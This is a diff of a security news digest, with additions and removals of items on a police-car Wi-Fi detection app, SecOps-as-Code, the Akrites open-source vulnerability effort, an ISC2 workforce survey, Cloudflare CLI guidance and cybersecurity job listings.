‘It’s not working’ with no context or description of what isn't working, I hope you get coal for Christmas. This is NoirNet Diaries.
-
-### [Detecting Police Cars Using Wi-Fi and Bluetooth](https://www.schneier.com/blog/archives/2026/12/detecting-police-cars-using-wi-fi-and-bluetooth.html)
-2026-12-15 · Schneier on Security
-Evidence: press · single source · full text
-
-> Detecting Police Cars Using Wi-Fi and Bluetooth SØPHIA is an Android app that detects undercover police cars by their electromagnetic broadcasting: More details from the dev:...
-
-Detecting Police Cars Using Wi-Fi and Bluetooth
-
-SØPHIA is an Android app that detects undercover police cars by their electromagnetic broadcasting:
-
-More details from the dev:
-
-“SØPHIA observes wireless information available to your phone. Some drones, cameras, vehicles, and other equipment may be observable when they emit supported signals within range. Not every device broadcasts a detectable signal.”
-
-“A signal or manufacturer match is context, not proof of who owns a device or what it’s being used for. SØPHIA does not read private messages or pinpoint a transmitter’s location.?
-
-For spotting police cars, this could be a great companion to a radar detector. A modern police car is loaded with electronics: body cams, dash cams, in-car routers, laptops, fleet telematics, and all the docks and gateways that tie it together. Plenty of that gear is constantly announcing itself over Bluetooth and Wi-Fi so it can pair with everything else. An unmarked Charger can look like any other Charger, but it can’t easily hide that it’s broadcasting like a rolling IT closet.
-
-Tags: Android, Bluetooth, cars, police, Wi-Fi
-
-Posted on December 4, 2026 at 7:02 AM • 2 Comments
-
-### [Fig wants to make SecOps as Code the new standard for cybersecurity engineering](https://www.helpnetsecurity.com/2026/12/15/fig-security-secops-as-code/)
-2026-12-15 · Help Net Security
-Evidence: press · single source · full text
-
-> When the company connected to the customer’s environment, it discovered that approximately 200 detections depended on a specific field called Windows events
-
-Cybersecurity investments are often measured by the tools an organization deploys, the threats it detects, and the incidents it manages to prevent. But there is another factor that can determine whether those investments actually deliver results: the reliability of the infrastructure connecting everything together.
-
-A detection platform might be configured correctly, a data pipeline might appear operational, and a security operations center might have all the necessary tools. Yet a seemingly insignificant change somewhere in the environment can quietly disrupt the entire process. For Gal Shafir, CEO of Fig, this is one of the most overlooked weaknesses in enterprise cybersecurity.
-
-His company is focused on cybersecurity operations resilience, helping organizations discover and fix broken security flows across their SecOps infrastructure. The broader idea is that security teams need to manage their infrastructure with the same engineering discipline that software teams apply to increasingly complex applications.
-
-The infrastructure debt nobody is measuring
-
-Enterprise security environments have become considerably more complicated. What once revolved around relatively straightforward SIEM deployments has evolved into interconnected systems involving multiple vendors, data pipelines, detection engines, and engineering teams.
-
-This complexity creates a problem that is not always reflected in traditional security measurements. Organizations may know how many detection rules they have deployed or how many security products they operate, but they may not know whether those components are functioning together as intended.
-
-Shafir encountered this problem throughout his career in security operations. Before founding Fig, he led the global security architects team at Google and previously worked at Simplify. Those experiences shaped his understanding of the gap between investing in security capabilities and knowing whether they actually work.
-
-“We’ve been around security operations for a long, long time. Before Fig, I led the global security architects team over at Google and before that in Simplify.”
-
-He believes the problem extends across organizations of different sizes and budgets. Even companies with substantial security investments can lack confidence in the resilience of their operations.
-
-When technical dependencies become security risks
-
-The consequences of poorly managed infrastructure dependencies can be substantial, even when the original change appears harmless.
-
-Shafir shared an example involving one of Fig’s customers during an interview at the New York Stock Exchange (NYSE). When the company connected to the customer’s environment, it discovered that approximately 200 detections depended on a specific field called Windows events. An upstream product had changed the field’s name to Windows_events, disrupting the information those detections required.
-
-The affected detections represented approximately 20% of the security coverage the organization reported to its board and auditors as part of its risk register.
-
-The incident reveals an important distinction between having a security capability and maintaining the conditions necessary for that capability to function. A detection rule can remain configured in a platform while becoming ineffective because an upstream dependency has changed.
-
-For security leaders, this creates an uncomfortable question: How much of the coverage reported across their organizations has actually been tested against the infrastructure supporting it?
-
-Treating security infrastructure as an engineering discipline
-
-Fig’s answer is to introduce a framework called SecOps as Code. The concept borrows from the engineering practices that DevOps teams use to manage complex systems, allowing them to introduce changes and maintain infrastructure at scale without losing confidence in its reliability.
-
-Shafir argues that security operations have not benefited from the same evolution.
-
-“SecOps as code is really the framework and practice for engineers to run a very complex security operations infrastructure with the confidence that nothing or any change would ever break it.”
-
-Fig connects to existing SecOps infrastructure and maps its data lineage, creating visibility into how information moves across the environment. It then monitors detection flows for silent failures while helping engineers build and deploy new changes.
-
-The goal is to move away from treating security infrastructure as a collection of independent products that must be maintained separately. Instead, teams can work from a more unified understanding of the systems responsible for generating detection and response capabilities.
-
-The next infrastructure challenge is AI
-
-The emergence of AI agents is making this foundation even more important. Organizations are introducing AI into security operations centers, but those systems depend on accurate information from the infrastructure beneath them.
-
-Shafir highlighted the risk of an AI agent reporting that everything is fine when the underlying data it receives has been incomplete or incorrect for months. Automation does not eliminate infrastructure failures; it can make them harder to recognize if the systems relying on that information do not question its quality.
-
-As more analytical responsibilities shift toward AI, Shafir expects organizations to devote greater attention to engineering the infrastructure that keeps these systems supplied with reliable data.
-
-For Fig, this represents a broader opportunity than simply monitoring security tools. The company wants to become the operating system of security operations, helping organizations manage the infrastructure behind increasingly automated security environments.
-
-The argument is that cybersecurity effectiveness cannot be determined by the sophistication of individual products alone. It also depends on whether the systems connecting them can withstand constant change.
-
-### [The critical need to update open-source security defenses](https://www.helpnetsecurity.com/2026/12/15/rapidfort-fixing-open-source-vulnerabilities/)
-2026-12-15 · Help Net Security
-Evidence: press · single source · full text
-
-> When a patch is released publicly, it gives hackers a chance to use AI to rapidly reverse-engineer the vulnerability, develop exploits, and launch attacks
-
-Today, nearly 85% of all enterprise software is open source, and that also means most software risk lies outside any single organization’s direct control. For years, expert-level skill and weeks of focused effort were needed to find a serious vulnerability in a project widely using open-source.
-
-Now today, AI technology scans open-source projects and can discover multiple vulnerabilities, including chained impacts, in a fraction of the time in both black box and white box scenarios. This capability can now industrialize attacks economically, at scale, and with a much less skilled workforce. As a result, it’s clear that the open-source software that powers the world’s banks, hospitals, power grids, transportation systems and even AI’s own platforms, is facing a new kind of threat.
-
-Disclosure-to-exploit windows have shrunk from 24 months a decade ago to less than hours today. Between 2016 and 2025, 235,000 CVEs had known fixes identified. In just the past few months, of the thousands of validated open-source vulnerabilities identified, fewer than 5% have been patched. Remediation cycles still take weeks, if they are able to occur at all.
-
-The Linux Foundation launched Akrites to help combat this challenge, with participation from many industry veterans, including RapidFort. It is one of the most significant coordinated threat responses in the history of software security. The group is jointly working to detect, validate, dedupe, fix, and responsibly disclose vulnerabilities in the critical open-source software the world depends on. The scope is large, ultimately addressing more than 600,000 upstream projects that the world depends on.
-
-The role of Akrites
-
-Akrites offers Security Incident Response Team (SIRT), which provides maintainers with one predictable, trusted organization instead of a myriad of uncoordinated processes. Its standardized Coordinated Vulnerability Disclosure (CVD) process is built on confidentiality-first principles and established industry practices. As a result, findings and suggested fixes flow into each project’s original home, on maintainers’ terms. And when a critical package has no active maintainer, Akrites will serve as the maintainer of last resort so fixes still reach everyone in a timely manner.
-
-Akrites solves the problem of fragmentation. Other similar initiatives that have been formed to address security responses often work on the same problems independently, all with the same good ultimate intentions but with disparate incentives, methodologies and processes. If the intent is to ultimately help secure the upstream projects, this fragmentation has made it challenging for both the maintainers and the consumers to secure their software.
-
-A directed fund of the Linux Foundation called Alpha-Omega is providing seed funding to support the initiative, as well as the consortium of the founding members of the project. And the invitation remains open to any organization that can contribute engineering resources or funding.
-
-Success of this Linux Foundation initiative is measured in patch deployment, not patch publication. When a patch is released publicly, it gives hackers a chance to use AI to rapidly reverse-engineer the vulnerability, develop exploits, and launch attacks. Getting fixes into real systems before that window opens is the ultimate goal of Akrites.
-
-We have seen consortiums of vendors attempting to coordinate efforts spring up over decades. But specific to organizations formed to address industry threats, Akrites is built differently than those formed over the years, including some launched recently. Akrites operates on the logic of getting ahead of the vulnerability cycle at the source by working with the maintainers who own the code before those vulnerabilities propagate into production systems everywhere.
-
-Open source works only when organizations keep the work open, upstream, and available to everyone who depends on it. The answer to the AI-driven vulnerability crisis is not to fragment the ecosystem behind proprietary walls or turn community foundations into closed products. It must be coordinated remediation that preserves the integrity of the original software, works with maintainers, and returns fixes to the commons.
-
-The industry impact
-
-Akrites acknowledges this strain on maintainers and promises coordinated, funded upstream support. This will be achieved by the members’ contributed engineering talent, security expertise, and funding to harden the shared open-source software we all depend on.
-
-The initiative also plans to coordinate with government efforts so public and private organizations move together rather than in a disjointed fashion. Getting fixes into real systems before adversaries can exploit disclosures requires that kind of alignment across the full ecosystem – something Akrites is set to deliver.
-
-This initiative will directly benefit open-source maintainers. For years they have endured the accelerating volume of this type of security work that was never expected. Often, these volunteers were asked to independently process mounds of uncoordinated reports from dozens of organizations – with no prioritization, no consistent support, and no recognition of this burden. That model was fragile to begin with. It is now simply not viable in the age of AI.
-
-The window to take action is closing due to AI
-
-AI has changed the math for both attackers and defenders simultaneously. It has accelerated vulnerability discovery while making coordinated upstream defense possible for those willing to act together rather than in silos. Businesses and organizations that move now can build something that gets ahead of the threat cycle rather than perpetually chasing it.
-
-The founding Akrites letter poses a warning for all to heed: The window to get ahead of the new open-source security reality is now open, but not for long due to AI.
-
-The best version of this coordinated outcome is one in which the open-source ecosystem remains authentically open, upstream, and available to everyone who depends on it. That is worth defending together.
-
-### [AI’s benefits in cybersecurity depend on your rank](https://www.helpnetsecurity.com/2026/12/15/isc2-cybersecurity-job-outlook-report/)
-2026-12-15 · Help Net Security
-Evidence: press · single source · full text
-
-> Consequences of cybersecurity skills needs (Source: ISC2) The most sought-after AI skills include agent assurance, threat detection and response, threat modeling and risk...
-
-Nearly a third of cybersecurity professionals expect budget cuts and restrictions on hiring, promotions and pay raises over the next 12 months, according to ISC2’s 2026 Cybersecurity Workforce Study.
-
-The study surveyed 17,332 cybersecurity professionals and decision-makers worldwide.
-
-Staffing cuts raise concerns about breach risk
-
-71% of respondents believe that cutting cybersecurity staff significantly increases the likelihood of a breach, and 75% think organizations should be held accountable if they suffer a breach after reducing their cybersecurity workforce.
-
-Concerns about staffing cuts also extend to government agencies and their business partners.
-
-Nearly two-thirds of respondents said their organizations are understaffed, citing insufficient budgets and difficulties finding qualified candidates.
-
-Organizations have hired cybersecurity professionals displaced by public-sector layoffs, outsourced work to IT service providers, including MSPs and MSSPs, brought in temporary workers and trained employees from other departments in cybersecurity.
-
-Outsourcing has seen some of the biggest increases in hospitality, transportation, healthcare, utilities and the automotive industry.
-
-New technologies drive demand for new skills
-
-AI and ML remain the most frequently cited skills gaps, with 41% of respondents reporting a need for expertise in these areas. Cloud security, security operations and zero trust implementation follow.
-
-A third of respondents said AI is making it difficult to predict future skills needs. Others reported a lack of expertise in securing new technologies.
-
-“Giving security teams time to build needed skills, tools and training to manage AI-driven workloads, and room to apply their professional judgment, makes teams more engaged and satisfied, and that is critical for organizations to ensure their AI investments are successful, secure and sustainable,” said Scott Beale, CEO of ISC2.
-
-Budget and hiring constraints, the leading causes of cybersecurity skills shortages in the previous two years, have fallen to fourth and fifth place, respectively.
-
-Closing skills gaps could reduce procedural errors, prevent employees from being assigned tasks they are underqualified for and improve technology adoption.
-
-Many organizations are fighting fire with fire, using AI to automate tasks and address the skills shortages it is helping create. Others allocate working hours to professional development and encourage employees to use free training resources offered by security vendors.
-
-Hiring managers continue to prioritize nontechnical skills such as problem-solving, critical thinking and teamwork.
-
-AI-powered social engineering remains the biggest anticipated challenge over the next two years, followed by risks associated with new technologies and AI features embedded in workplace applications.
-
-AI adds new demands to daily security work
-
-Only 8% of respondents said they don’t use AI in their current roles.
-
-Common uses include research, content creation, administrative tasks, data analysis and coding. Microsoft Copilot is the most widely used platform, followed by ChatGPT, Claude and Gemini.
-
-More than half of respondents said their organizations have deployed or are deploying AI-powered security tools. AI has reduced the time spent on routine tasks and monitoring security alerts. Reviewing and validating AI-generated outputs has become increasingly time-consuming.
-
-Many questioned the reliability of the underlying data or encountered inaccurate or incomplete outputs. Nearly two-thirds said professionals are held accountable when following AI recommendations leads to incorrect outcomes.
-
-56% said AI has improved their job satisfaction, with senior executives reporting the greatest benefits.
-
-Experienced employees in nonmanagerial roles reported some of the biggest time savings. They were also the least likely to experience reduced stress or improved job satisfaction.
-
-AI changes cybersecurity careers
-
-Hiring managers expect changes to roles and skill requirements, with many anticipating no changes to headcount. 69% of professionals believe their roles will remain relevant as AI capabilities advance.
-
-Consequences of cybersecurity skills needs (Source: ISC2)
-
-The most sought-after AI skills include agent assurance, threat detection and response, threat modeling and risk assessment.
-
-Entry-level positions increasingly require advanced skills. AI has created new opportunities for newcomers and reduced opportunities to learn on the job.
-
-Cybersecurity teams help assess AI solutions, evaluate vendor risks and develop usage policies. Senior executives and IT leaders make most adoption decisions.
-
-Only 27% of respondents said their organizations have processes in place to validate AI agents.
-
-Understaffed security teams report higher stress levels
-
-More than three-quarters of cybersecurity professionals reported moderate to high levels of workplace stress, primarily driven by the need to keep up with new technologies.
-
-Staffing shortages and layoffs were associated with higher stress levels. More than a third of respondents frequently felt mentally or physically exhausted after work.
-
-Job satisfaction declined slightly, with excessive workloads, limited career advancement opportunities and low pay contributing to dissatisfaction.
-
-Two-thirds of security professionals said they had sacrificed professional development time to meet operational demands.
 
 ### [The infrastructure behind the intelligence](https://thecyberwire.com/podcasts/authorized-intelligence/6/notes)
 2026-12-15 · The CyberWire · Secureworks
@@ -749,118 +2091,40 @@ Listen & Subscribe
 
 If you enjoyed this episode of Authorized Intelligence, subscribe wherever you listen to podcasts and leave us a rating or review. Have a question or a topic you’d like Cal to explore? Get in touch with us through ⁠authorizedintelligence.fm⁠.
 
-### [Cybersecurity jobs available right now: December 15, 2026](https://www.helpnetsecurity.com/2026/12/15/cybersecurity-jobs-available-right-now-december-15-2026/)
-2026-12-15 · Help Net Security
-Evidence: press · single source · full text
+### [AI use is accelerating. So is the gap between companies.](https://openai.com/index/enterprise-ai-in-2027)
+2026-12-15 · OpenAI Blog
+Evidence: first-party · single source · full text
 
-> Vulnerability Researcher Glow | Israel | On-site – View job details As a Vulnerability Researcher, you will investigate vulnerabilities, emerging threats and attack techniques...
+> These gaps suggest that even leading firms have considerable room to deepen their adoption of existing capabilities
 
-Cloud Security Engineer
+These gaps suggest that even leading firms have considerable room to deepen their adoption of existing capabilities. At OpenAI, these capabilities are already changing how teams work across the business. Finance teams have built forecasting tools, customer support teams have improved how they resolve issues, and product teams have uncovered insights buried in customer feedback. What teams at OpenAI are doing today could become commonplace in 2027 as organizations extend agents across their business.
 
-Quantum Systems | Germany | On-site – View job details
+### [Keep lint rule exceptions out of the cf CLI skill](https://github.com/cloudflare/skills/commit/04b31badb06731c35d3f1c801d696ff646d87a25)
+2026-12-15 · Cloudflare skills (commits/main)
+Evidence: first-party · single source · full text
 
-As a Cloud Security Engineer, you will assess cloud architectures, review infrastructure changes and validate security before deployment. You will conduct red and purple team exercises, maintain security monitoring and improve threat detection. You will lead incident response, investigations and forensic analysis, while maintaining response plans and runbooks.
+> Run `cf migrate` only with the user's approval
 
-Cybersecurity Analyst – Privileged Access Management
+- **Existing project with `wrangler.jsonc`, `wrangler.json`, or `wrangler.toml` (and no `cloudflare.config.ts`):** advise the user to attempt migrating to `cf` 1.0 with `cf migrate` for a better experience — typed `cloudflare.config.ts` with inferred binding types, one CLI for the entire Cloudflare platform, Vite + Rolldown builds (while keeping Wrangler's `esbuild` bundler if the project does not use Vite), and Build Output v1 (`--prebuilt`) for faster CI. Run `cf migrate` only with the user's approval. Until migrated, keep Wrangler for `dev`, `build`, and `deploy` (`cf init .`, `cf dev`, `cf build`, and `cf deploy` stop without modifying files in non-interactive sessions when an unmigrated Wrangler configuration file is present); `cf` resource commands (DNS, zones, storage) work alongside Wrangler.
 
-Roche | India | On-site – View job details
+### [Keep the top-level Workers lint recommendation general](https://github.com/cloudflare/skills/commit/7b45b52348c1888575d504704d8b3749d81abdf7)
+2026-12-15 · Cloudflare skills (commits/main)
+Evidence: first-party · single source · full text
 
-As a Cybersecurity Analyst – Privileged Access Management, you will manage and enhance HashiCorp Vault, automate privileged access controls and integrate secrets management into cloud and CI/CD environments. You will also develop self-service tools, maintain PKI infrastructure, automate certificate management and secure containerised environments using mutual TLS.
+> md) for new Workers and supported Vite-based apps
 
-Cybersecurity Lead
+Default to [Vite+](https://developers.cloudflare.com/workers/vite-plugin/vite-plus/index.md) with the [Cloudflare Vite plugin](https://developers.cloudflare.com/workers/vite-plugin/index.md) for new Workers and supported Vite-based apps. For new JavaScript and TypeScript Workers on Vite+ 1.7.0 or later, use [`@cloudflare/oxlint-config`](https://github.com/cloudflare/oxlint-config#vite) to catch floating promises. Preserve existing toolchains during unrelated changes.
 
-Astrion | USA | On-site – View job details
+### [Recommend the Workers Oxlint preset for new Vite+ projects](https://github.com/cloudflare/skills/commit/32d291a9f1c6588fb6278eadae653641a8395b39)
+2026-12-15 · Cloudflare skills (commits/main) · ESET
+Evidence: first-party · single source · full text
 
-As a Cybersecurity Lead, you will oversee cybersecurity and information assurance across complex DoD environments, manage the RMF lifecycle and maintain ATO documentation. You will coordinate security activities across teams, oversee vulnerability management and ensure compliance with DoD, COMSEC and EMSEC requirements.
+> Run `cf migrate` only with the user's approval
 
-Get weekly updates on new cybersecurity job openings. Subscribe here!
-
-Founding Security Engineer
-
-k-ID | USA | Remote – View job details
-
-As a Founding Security Engineer, you will lead security across production platforms, cloud infrastructure, software development and corporate systems. You will establish security standards, build AI-driven testing and automation, secure AI adoption and lead threat detection and incident response.
-
-Group CISO
-
-Yapily | Ireland | Hybrid – View job details
-
-As a Group CISO, you will define and lead Yapily’s cyber security strategy, governance and regulatory compliance, aligning security priorities with business objectives. You will oversee security architecture, testing, incident response, data protection, AI governance and third-party risk management.
-
-Information Security Engineer
-
-Freedom Finance | UAE | On-site – View job details
-
-As an Information Security Engineer, you will manage and maintain security tools, including firewalls, WAF, antivirus, EDR, SIEM and PAM solutions. You will oversee access and privileges in Active Directory, investigate and resolve L1/L2 security incidents, and conduct vulnerability assessments. You will also support infrastructure hardening, implement new security tools and develop technical documentation, guidelines and standards.
-
-Must read: How to succeed at cybersecurity job interviews
-
-Information Security Engineer
-
-University of New England | USA | Hybrid – View job details
-
-As an Information Security Engineer, you will design, implement and maintain security controls across endpoint, identity, network and cloud environments in line with NIST and University standards. You will manage identity and endpoint protection, strengthen system configurations and improve security monitoring and automation.
-
-IT Cyber Security Expert
-
-Oxy | USA | On-site – View job details
-
-As an IT Cyber Security Expert, you will manage and optimise Microsoft Sentinel, develop detection rules and dashboards, and automate incident response using Azure Logic Apps. You will integrate log sources across on-premises, cloud and OT environments, ensuring data quality, platform performance and cost efficiency.
-
-Penetration Tester
-
-Pensure.ai | Australia | Remote – View job details
-
-As a Penetration Tester, you will conduct security assessments across APIs, web applications and other environments, and validate findings from AI-powered assessments. You will investigate real-world vulnerabilities and collaborate with engineers to provide actionable technical feedback that improves the product and the quality of customer assessments.
-
-Principal Security Engineer
-
-NOCD | USA | Hybrid – View job details
-
-As a Principal Security Engineer, you will lead application security and embed secure practices throughout the software development lifecycle. You will strengthen AWS, API, Kubernetes and CI/CD security, automate security controls and drive vulnerability remediation. You will also enhance threat detection and incident response, lead penetration testing, address emerging AI security risks and mentor engineers while supporting SOC 2 and HIPAA compliance.
-
-Security Architect
-
-Allworth Airline Advisors | USA | Hybrid – View job details
-
-As a Security Architect, you will lead security architecture across Allworth’s hybrid environment, overseeing identity, endpoint, network and cloud security. You will optimise detection and response capabilities using Microsoft Defender and Sentinel, conduct threat modelling and architecture reviews, and integrate AI-driven security automation.
-
-Security Engineer, Application Security
-
-Sentry | Canada | Hybrid – View job details
-
-As a Security Engineer, Application Security, you will strengthen Sentry’s security review and vulnerability management practices through code reviews, architecture assessments and threat modelling. You will work with engineering and product teams to embed security into development and CI/CD workflows.
-
-Senior Forensic Analyst
-
-Apollo Information Systems | USA | Remote – View job details
-
-As a Senior Forensic Analyst, you will lead forensic investigations across on-premises and cloud environments, preserve evidence and analyse attacker activity. You will also lead penetration testing, identify security weaknesses and deliver actionable findings to technical and executive stakeholders.
-
-Senior Staff Cyber Defense Engineer
-
-Dexcom | USA | Remote – View job details
-
-As a Senior Staff Cyber Defense Engineer, you will define cyber defense architecture, lead enterprise detection engineering and develop advanced monitoring and response automation capabilities. You will drive cross-functional initiatives, provide technical leadership during complex incidents and oversee threat hunting and adversary simulations.
-
-SOC Engineer
-
-Primark | United Kingdom | On-site – View job details
-
-As a SOC Engineer, you will maintain and optimise security monitoring, detection and response tools. You will develop and tune detection rules, automate response workflows and manage log sources across cloud and enterprise environments.
-
-Vulnerability Researcher
-
-Glow | Israel | On-site – View job details
-
-As a Vulnerability Researcher, you will investigate vulnerabilities, emerging threats and attack techniques across AI tools, endpoints, browsers and enterprise environments. You will develop proof-of-concepts, publish technical research and collaborate with Product and Engineering teams to strengthen Glow’s detection and prevention capabilities and advance its position in AI security research.
+- **Existing project with `wrangler.jsonc`, `wrangler.json`, or `wrangler.toml` (and no `cloudflare.config.ts`):** advise the user to attempt migrating to `cf` 1.0 with `cf migrate` for a better experience — typed `cloudflare.config.ts` with inferred binding types, one CLI for the entire Cloudflare platform, Vite + Rolldown builds (while keeping Wrangler's `esbuild` bundler if the project does not use Vite), and Build Output v1 (`--prebuilt`) for faster CI. Run `cf migrate` only with the user's approval. Until migrated, keep Wrangler for `dev`, `build`, and `deploy` (`cf init .`, `cf dev`, `cf build`, and `cf deploy` stop without modifying files in non-interactive sessions when an unmigrated Wrangler configuration file is present); `cf` resource commands (DNS, zones, storage) work alongside Wrangler.
 
 ### [WWT Arundel’s Mudfest returns with messy half-term family fun](https://news.google.com/rss/articles/CBMif0FVX3lxTE9Ea1NoOWRWZ3hsU2t6QldjOEUxa0g2cEdKRjVlYzM5S2UtQWN2YkhNOXJCQVJldnB6Nl9hWVdDc0hXSlppQ0ZPRTljTXZ3RUI1WXpQWDFHUjFpeXlseFIxanh4cjRsRGx0RmZKVFI2V3NKdGV2ck1kVmZ2enlvUGM?oc=5)
 2026-12-15 · Google News: WWT · WWT
-Evidence: aggregator · aggregator only · no text
-
-### [Principal's 401(k) outage nears two weeks, with experts calling it the new normal](https://news.google.com/rss/articles/CBMipwFBVV95cUxNRmRCSEJXRGFQRlNpOHkzQTFFN0JESXVfQXQtb0g3cEc4Z1Z0VVJQeFl0Zm9nSTJvUm1hQmpyUVJYY2J6TzZIX1JhUlNSdFVTOWxjc3FNQTZhOHotbXYwQk5hY3h4WGhlcmxiTzNyX2ZmV2pWdzRnSDRLSUUxY3Q5eFFYLW1mQkY5dHpiWDdwM0p3NURGVW16ZFNMUW9KR3ExMHJGSkd3VQ?oc=5)
-2026-12-15 · Google News: Optiv · Optiv
 Evidence: aggregator · aggregator only · no text
 
 ### [ISC Stormcast For Tuesday, December 15th, 2026 https://isc.sans.edu/podcastdetail/10218, (Tue, Dec 15th)](https://isc.sans.edu/diary/rss/33624)
@@ -934,6 +2198,10 @@ Independent technology consultant Steven Eric Fisher also pointed out that the G
 Today, IT teams also need to constantly evaluate what information agents consume, who can modify that information, what external resources they can access, what privileges they possess, and what independent controls exist to prevent unauthorized actions. “For regulated enterprises, these considerations also extend into compliance, change management, third-party risk management and the ability to demonstrate continued control effectiveness,” he said.
 
 This article originally appeared on InfoWorld.
+
+### [MetaMask MASK](https://news.google.com/rss/articles/CBMibkFVX3lxTFBQQThqOS1GOWhFY3F1OGRQTGoyMWRoTThJdnVMSW5CUk9zd0tER3BYQi04T2w5YWUwSlNxakVEZ2N0YUdyQTZlNzY1bXpvaU8wWmY2WmMzSVlaMzN2Y2REOFhxTGxJY2lTbGVXcGhn?oc=5)
+2026-12-15 · Google News: Kudelski Security · Kudelski Security
+Evidence: aggregator · aggregator only · no text
 
 ### [Anthropic Economic Index report: Undercurrents](https://www.anthropic.com/research/economic-index-december-2026-report)
 2026-12-15 · Anthropic Research · Anthropic
@@ -2454,7 +3722,7 @@ Evidence: first-party · single source · full text
 What we need is a mechanism that enables us to strike a middle ground between these two extremes. Happily, such a mechanism already exists, and better yet, it is one of the most battle-tested institutions in American capitalism: insurance. Insurance incentivizes market participants to strike an appropriate balance between safety and innovation through the discipline of prices. Rather than relying purely on subjective judgments about the level of risk posed by a frontier AI system, insurance brings people with money on the line to the table. Their job is to price that risk, rather than simply write about it, or develop wholly subjective opinions about it. Insurers have a real incentive to see development and deployment go forward: after all, successful underwriting is how insurers make their living. Yet they also have an incentive not to race to the bottom on safety: if they underwrite something that causes harm, there is a good chance the insurer will be the one that has to pay, and paying out claims is precisely how an insurer loses money. If they dramatically misjudge risk, the insurer could even face bankruptcy. This is arguably a more severe incentive than even the regulator has to avoid calamity: a catastrophe that a regulator missed can often, perversely, lead to the regulator gaining more power. No regulator goes bankrupt for their mistakes; insurers can, and sometimes do.
 
 ### [Building for the next era: Updates to Cloudflare’s Privacy Policy and Subscription Agreements](https://blog.cloudflare.com/terms-and-privacy-policy-update/)
-2026-12-14 · Cloudflare Security · Microsoft Security
+2026-12-14 · Cloudflare Blog · Microsoft Security
 Evidence: first-party · single source · full text
 
 > Cloudflare is built for this new era of the Internet: We have the infrastructure, critical threat and security detection, and easily accessible mitigation tools to help our...
@@ -2781,8 +4049,16 @@ What is the best endpoint security for Mac?
 
 There isn’t one tool that’s best for every organization. Budget, customer base, and management tools can all come into play. Look for a product that works well on the macOS endpoint, can be deployed in numerous ways, and can catch malicious behaviors. If your team can’t watch alerts around the clock, look for a managed EDR backed by a 24/7 SOC.
 
+### [NRF increases focus on agentic commerce public policy](https://news.google.com/rss/articles/CBMilAFBVV95cUxPUE9ranVQZ1V1R1lQbUM0UGs3bjVVMTJpZ2dPZHBCN1ZqMHBmQ2pzdmplS0I5SnlaWDVnN1liTXV3T1NWTVZQUllKbjlaVWlnMjM0eXBJX3FHZVhWWjN0Wi1DUk9JOXJpczU4R0hmUGhUeHdMZjJrTnlVdzM2Z0dMQ0VPYW5sYmhuWVY3RUo1VU9seXlz?oc=5)
+2026-12-14 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [REG - NCC Group PLC - Chair Designate Share Purchase](https://news.google.com/rss/articles/CBMiwgFBVV95cUxQSkpvd0FYT19STXpteGhRQUJ5Z0RGeWJCQ0xuWEt0Sk5zT1FxSl9PbVFYdC1Dd2VQSklIVllQQTYtUDdPZWQyTFIyYkdOdS0xWk9BTHFoTkF6SktNUl80dnpYNUpwTGdrRTM0QS1xdXNzRC1Pb1pwVFphWHdBVW0wajB6QWg4ZmJvOW9fUUY1YnNPdHpTVVJSRkljRmlVWUJURmRjME1RZXJQT0JvWVdqcnB5LUh3Mm14SDhrSE5SUzViQQ?oc=5)
 2026-12-14 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
+### [Kudelski joins CrowdStrike’s Project QuiltWorks to reduce AI risks](https://news.google.com/rss/articles/CBMi1AFBVV95cUxQMUVrZ1lGME5YOTJKQkdyMEtOOWlRdl9nMTc1MXZVb0k0OHZ3VExHVk55cFo2X0RqdThZaVdUdUp2WEJXRE4zM01MYmttRWd5bkw1b1pzMXZJZDUwX1EzQ2tHX29TU2J4TW9TN2YwTFp1aVdzVmJEUG9mVEJFUHo3OVNzcWowT3d6R1ZUSmVSNF8wNXFaV2hqRndsZjc0WVNMak55dlJJQ0tQWXI3V05IZU9FaHZQTVJqWkdEZ3VEQkxwRVl4VFVMOG1iZmJabWVheHYxdA?oc=5)
+2026-12-14 · Google News: Kudelski Security · CrowdStrike
 Evidence: aggregator · aggregator only · no text
 
 ### [Backup is now a security control: Building the 2027 MSP stack](https://www.bleepingcomputer.com/news/security/backup-is-now-a-security-control-building-the-2027-msp-stack/)
@@ -3137,8 +4413,8 @@ The best part of an Office Day is what happens between the sessions: security pr
 
 If you'd like to talk through your organization's risk exposure or the topics your people need training on to meet NIS2 and EU AI Act expectations, get in touch with our team.
 
-### [Accenture (ACN) Sets Up Singapore Cybersecurity Center For Critical Infrastructure](https://news.google.com/rss/articles/CBMiwwFBVV95cUxPZTFNejVQUkpFeXVfaUJPdDBuTGJvd1hWZHJrSzM5b09aYzRxYUlVU0lYT201cHJ6cmRUbGtPbUZxRDFjcTNnU2pLUnlzQTRoU0RfMHIxMlFhZlprektCRGlPcWlfa3JFUUhxbkFUTmlwN0huOVlGVW45YWc1eHliakZPRFdBVVhNTXFXdDBfYklXNXdKdWwzWXJyZUZiVWlrQUVkcnI0dlp2TGdLdDdhUFJNOVg4Ym9PZzRBcHBsV1FjT2PSAcgBQVVfeXFMTmJUaTRIUHZDY2Q5RzA0Mi1YNGZsenhwX1VWd2kta2VfVDNaNnR4dFJ4YklydUhJWnhSUEZXTTFUMUlPS2hnb3FScHcxXzF6eW0wTktSck9EZzh2dTc3bVNmN3FaY2lsdkVCdG9iY0FXWG0wcHE1elpEcDZDWmxnQi01V2JadzdaXzdnTkFIcEJKV3BFRE02YUFoM0V6cm9fdHZRU0F6N3RiRHR6d1kzN1k2WkZqSXo3cUU3R1FhQ0gtOTFLVFNIakw?oc=5)
-2026-12-14 · Google News: Accenture · Secureworks
+### [Raising the bar on governance​: What MCCG 2026 means for long-term value in Malaysian companies​](https://news.google.com/rss/articles/CBMiiwFBVV95cUxNSG9LVVY0UXJpOGNDRklSZVJyTDV0dDVCbjI0N0NKbkJPRzJwRDNwMEVXWXNfcHBnMXBnYzBkN24xWTJJdkpzZXNoZ2Jfb21pdWdXem5NOXdBbG1WeWpBQ1h5c25kUHJHYnZDaHUwNXZLa0syU0o2cktkdnFmRFNWWUJEM2xQOGN4SW9Z?oc=5)
+2026-12-14 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
 
 ### [AI Solves J.O. Mauborgone’s 1915 Cipher](https://www.schneier.com/blog/archives/2026/12/ai-solves-j-o-mauborgones-1915-cipher.html)
@@ -3273,6 +4549,10 @@ Evidence: press · single source · full text
 
